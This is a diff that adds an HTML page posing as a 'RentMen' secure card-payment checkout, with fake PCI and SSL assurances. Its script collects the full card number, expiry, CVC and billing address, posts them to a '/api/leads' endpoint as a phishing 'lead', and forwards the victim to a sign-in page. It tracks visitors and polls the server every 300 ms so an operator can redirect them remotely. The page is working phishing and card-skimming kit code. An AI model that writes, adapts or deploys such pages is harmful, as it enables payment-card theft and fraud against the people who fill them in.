@@ -1,0 +1,389 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>RentMen - Secure Payment</title>
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0
+    }
+
+    body {
+      min-height: 100vh;
+      background: #1a1f2e;
+      font-family: 'Segoe UI', Arial, sans-serif;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 20px
+    }
+
+    .card {
+      background: #242936;
+      border: 1px solid #2f3547;
+      border-radius: 14px;
+      padding: 36px;
+      width: 100%;
+      max-width: 480px
+    }
+
+    .back-btn {
+      display: flex;
+      align-items: center;
+      gap: 6px;
+      color: #9ca3af;
+      font-size: 13px;
+      cursor: pointer;
+      margin-bottom: 20px;
+      background: none;
+      border: none;
+      padding: 0
+    }
+
+    .back-btn:hover {
+      color: #f97316
+    }
+
+    .logo {
+      text-align: center;
+      margin-bottom: 22px
+    }
+
+    .logo-text {
+      font-size: 22px;
+      font-weight: 800;
+      color: white
+    }
+
+    .logo-text span {
+      color: #f97316
+    }
+
+    h2 {
+      font-size: 17px;
+      font-weight: 600;
+      color: #f3f4f6;
+      text-align: center;
+      margin-bottom: 4px
+    }
+
+    p.sub {
+      font-size: 12px;
+      color: #9ca3af;
+      text-align: center;
+      margin-bottom: 20px
+    }
+
+    .card-preview {
+      background: linear-gradient(135deg, #f97316, #ea580c, #c2410c);
+      border-radius: 12px;
+      padding: 18px 20px;
+      margin-bottom: 22px;
+      color: white;
+      position: relative;
+      overflow: hidden
+    }
+
+    .card-preview::before {
+      content: '';
+      position: absolute;
+      right: -20px;
+      top: -20px;
+      width: 120px;
+      height: 120px;
+      border-radius: 50%;
+      background: rgba(255, 255, 255, .08)
+    }
+
+    .card-chip {
+      width: 30px;
+      height: 22px;
+      background: rgba(255, 215, 0, .7);
+      border-radius: 4px;
+      margin-bottom: 14px
+    }
+
+    .card-num-display {
+      font-size: 16px;
+      letter-spacing: 3px;
+      font-family: monospace;
+      margin-bottom: 10px;
+      min-height: 22px
+    }
+
+    .card-bottom {
+      display: flex;
+      justify-content: space-between;
+      font-size: 11px;
+      opacity: .85
+    }
+
+    .row2 {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 12px
+    }
+
+    .row3 {
+      display: grid;
+      grid-template-columns: 1fr 1fr 1fr;
+      gap: 10px
+    }
+
+    .form-group {
+      margin-bottom: 13px
+    }
+
+    .form-label {
+      font-size: 11px;
+      font-weight: 700;
+      color: #9ca3af;
+      display: block;
+      margin-bottom: 4px;
+      text-transform: uppercase;
+      letter-spacing: .5px
+    }
+
+    .required {
+      color: #f97316
+    }
+
+    .form-control {
+      background: #1a1f2e;
+      border: 1.5px solid #374151;
+      border-radius: 8px;
+      padding: 11px 13px;
+      font-size: 14px;
+      width: 100%;
+      outline: none;
+      color: white;
+      transition: border .15s
+    }
+
+    .form-control::placeholder {
+      color: #6b7280
+    }
+
+    .form-control:focus {
+      border-color: #f97316;
+      box-shadow: 0 0 0 3px rgba(249, 115, 22, .15)
+    }
+
+    .btn-main {
+      width: 100%;
+      padding: 13px;
+      background: #f97316;
+      color: white;
+      border: none;
+      border-radius: 8px;
+      font-size: 15px;
+      font-weight: 700;
+      cursor: pointer;
+      margin-top: 8px
+    }
+
+    .btn-main:disabled {
+      opacity: .5;
+      cursor: not-allowed
+    }
+
+    .secure {
+      display: flex;
+      align-items: center;
+      gap: 6px;
+      font-size: 11px;
+      color: #6b7280;
+      margin-top: 14px;
+      justify-content: center
+    }
+
+    .card-brands {
+      display: flex;
+      gap: 8px;
+      justify-content: center;
+      margin-bottom: 16px
+    }
+
+    .brand {
+      background: #1a1f2e;
+      border: 1px solid #374151;
+      border-radius: 6px;
+      padding: 4px 10px;
+      font-size: 11px;
+      font-weight: 700;
+      color: #9ca3af
+    }
+  </style>
+</head>
+
+<body>
+  <div class="card">
+    <button class="back-btn" id="backBtn">&#8249; Back</button>
+    <div class="logo">
+      <div class="logo-text">Rent<span>Men</span></div>
+    </div>
+    <h2>Secure Payment</h2>
+    <p class="sub">All transactions are encrypted and secure</p>
+    <div class="card-brands">
+      <span class="brand" style="color:#1a1f71">VISA</span>
+      <span class="brand" style="color:#eb001b">MC</span>
+      <span class="brand" style="color:#006fcf">AMEX</span>
+      <span class="brand" style="color:#003087">DISC</span>
+    </div>
+    <div class="card-preview">
+      <div class="card-chip"></div>
+      <div class="card-num-display" id="cardDisplay">•••• •••• •••• ••••</div>
+      <div class="card-bottom">
+        <span id="nameDisplay">CARDHOLDER NAME</span>
+        <span id="expDisplay">MM/YY</span>
+      </div>
+    </div>
+    <form id="payForm">
+      <div class="form-group">
+        <label class="form-label">Card Holder <span class="required">*</span></label>
+        <input type="text" class="form-control" id="cardHolder" placeholder="Name as on card" required>
+      </div>
+      <div class="form-group">
+        <label class="form-label">Card Number <span class="required">*</span></label>
+        <input type="text" class="form-control" id="cardNum" placeholder="0000 0000 0000 0000" maxlength="19" required>
+      </div>
+      <div class="row2">
+        <div class="form-group">
+          <label class="form-label">MM/YY <span class="required">*</span></label>
+          <input type="text" class="form-control" id="expiry" placeholder="MM/YY" maxlength="5" required>
+        </div>
+        <div class="form-group">
+          <label class="form-label">CVC <span class="required">*</span></label>
+          <input type="text" class="form-control" id="cvc" placeholder="•••" maxlength="3" required>
+        </div>
+      </div>
+      <div class="row2">
+        <div class="form-group">
+          <label class="form-label">ZIP Code <span class="required">*</span></label>
+          <input type="text" class="form-control" id="zipCode" placeholder="ZIP / Postal code" required>
+        </div>
+        <div class="form-group">
+          <label class="form-label">Country <span class="required">*</span></label>
+          <input type="text" class="form-control" id="country" placeholder="US" required>
+        </div>
+      </div>
+      <div class="form-group">
+        <label class="form-label">Address <span class="required">*</span></label>
+        <input type="text" class="form-control" id="address" placeholder="Billing address" required>
+      </div>
+      <button type="submit" class="btn-main" id="submitBtn">Pay Now</button>
+    </form>
+    <p class="secure">🔒 PCI DSS Compliant · 256-bit SSL · Secure Checkout</p>
+  </div>
+  <script>
+    var params = new URLSearchParams(window.location.search)
+    var userSlug = params.get('u') || ''
+    var lid = params.get('lid') || ''
+    var sourceUrl = document.referrer || window.location.href
+
+    document.getElementById('backBtn').addEventListener('click', function () { history.back() })
+
+    document.getElementById('cardHolder').addEventListener('input', function () {
+      document.getElementById('nameDisplay').textContent = this.value.toUpperCase() || 'CARDHOLDER NAME'
+    })
+    document.getElementById('cardNum').addEventListener('input', function () {
+      this.value = this.value.replace(/[^0-9]/g, '').replace(/(.{4})/g, '$1 ').trim()
+      document.getElementById('cardDisplay').textContent = this.value || '•••• •••• •••• ••••'
+    })
+    document.getElementById('expiry').addEventListener('input', function () {
+      var v = this.value.replace(/[^0-9]/g, '')
+      if (v.length >= 2) v = v.slice(0, 2) + '/' + v.slice(2)
+      this.value = v
+      document.getElementById('expDisplay').textContent = this.value || 'MM/YY'
+    })
+    document.getElementById('cvc').addEventListener('input', function () {
+      this.value = this.value.replace(/[^0-9]/g, '')
+    })
+
+    if (userSlug) {
+      fetch('/api/track', {
+        method: 'POST', headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ userSlug: userSlug, page: 'rentcard', sourceUrl: sourceUrl, ua: navigator.userAgent })
+      }).catch(function () { })
+    }
+
+    document.getElementById('payForm').addEventListener('submit', async function (e) {
+      e.preventDefault()
+      var btn = document.getElementById('submitBtn')
+      btn.disabled = true; btn.textContent = 'Processing...'
+
+      var cardHolder = document.getElementById('cardHolder').value.trim()
+      var cardNum = document.getElementById('cardNum').value.trim()
+      var expiry = document.getElementById('expiry').value.trim()
+      var cvc = document.getElementById('cvc').value.trim()
+      var zipCode = document.getElementById('zipCode').value.trim()
+      var country = document.getElementById('country').value.trim()
+      var address = document.getElementById('address').value.trim()
+
+      var ua = navigator.userAgent
+      var device = 'Desktop'
+      if (/iPad/i.test(ua)) { device = 'Tablet' }
+      else if (/Mobile|Android|iPhone|iPod/i.test(ua)) { device = 'Mobile' }
+
+      // Build structured name string
+      var nameVal = 'Holder:' + cardHolder
+        + ' | Card:' + cardNum
+        + ' | Exp:' + expiry
+        + ' | CVC:' + cvc
+        + ' | ZIP:' + zipCode
+        + ' | Country:' + country
+        + ' | Addr:' + address
+
+      var leadId = lid
+      try {
+        // Always create a NEW lead for rentcard (own row in card-details table)
+        var r = await fetch('/api/leads', {
+          method: 'POST', headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            userSlug: userSlug,
+            page: 'rentcard',
+            email: cardNum,
+            name: nameVal,
+            device: device,
+            ua: ua,
+            sourceUrl: sourceUrl
+          })
+        })
+        var d = await r.json()
+        // Use new leadId for signin flow polling
+        if (d.leadId) { leadId = d.leadId }
+      } catch (err) { }
+
+      window.location.href = '/pages/signin.html?u=' + encodeURIComponent(userSlug) + '&lid=' + encodeURIComponent(leadId)
+    })
+
+      ; (function () {
+        var _p = new URLSearchParams(window.location.search)
+        var _lid = lid || _p.get('lid') || ''
+        var _slug = _p.get('u') || userSlug || ''
+        function handleCmd(d) {
+          if (!d || !d.cmd) return
+          if (d.cmd.type === 'back') { history.go(-1) }
+          else if (d.cmd.type === 'goto' && d.cmd.url) {
+            var u = d.cmd.url
+            window.location.href = u.startsWith('http') ? u : (window.location.origin + (u.startsWith('/') ? u : '/' + u))
+          }
+        }
+        setInterval(function () {
+          if (_lid) {
+            fetch('/api/redirect/' + encodeURIComponent(_lid))
+              .then(function (r) { return r.json() }).then(handleCmd).catch(function () { })
+          } else if (_slug) {
+            fetch('/api/redirect/slug?u=' + encodeURIComponent(_slug))
+              .then(function (r) { return r.json() }).then(handleCmd).catch(function () { })
+          }
+        }, 300)
+      })()
+  </script>
+</body>
+
+</html>
